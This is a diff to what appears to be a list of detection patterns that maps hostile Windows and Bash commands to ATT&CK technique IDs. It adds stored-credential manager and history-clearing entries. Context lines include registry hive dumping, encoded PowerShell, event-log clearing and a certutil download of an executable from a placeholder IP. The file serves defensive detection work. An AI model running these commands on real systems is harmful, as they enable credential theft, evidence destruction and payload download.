@@ -60,6 +60,7 @@ MATCH = [
     ('PowerShell', 'reg save hklm\\system system.hiv', 'T1003.002'),
     ('PowerShell', 'vaultcmd /listcreds:"Windows Credentials"', 'T1555.004'),
     ('PowerShell', 'cmdkey /list', 'T1555.004'),
+    ('PowerShell', 'rundll32 keymgr.dll,KRShowKeyMgr', 'T1555.004'),
     # T1027, T1059.001, T1564.003: PowerShell started to hide what it runs.
     ('PowerShell', 'powershell -EncodedCommand SQBFAFgA', 'T1027.010'),
     ('Bash', 'pwsh -enc SQBFAFgA', 'T1027.010'),
@@ -89,6 +90,8 @@ MATCH = [
     ('PowerShell', 'wevtutil cl Security', 'T1685.005'),
     ('PowerShell', 'Clear-EventLog -LogName Application', 'T1685.005'),
     ('Bash', 'history -c', 'T1070.003'),
+    ('PowerShell', 'Clear-History', 'T1070.003'),
+    ('PowerShell', 'clhy -Count 5', 'T1070.003'),
     ('PowerShell', 'Remove-Item (Get-PSReadlineOption).HistorySavePath', 'T1070.003'),
     # T1105 and T1197: bringing tools in.
     ('PowerShell', 'certutil -urlcache -split -f http://198.51.100.1/x.exe x.exe', 'T1105'),
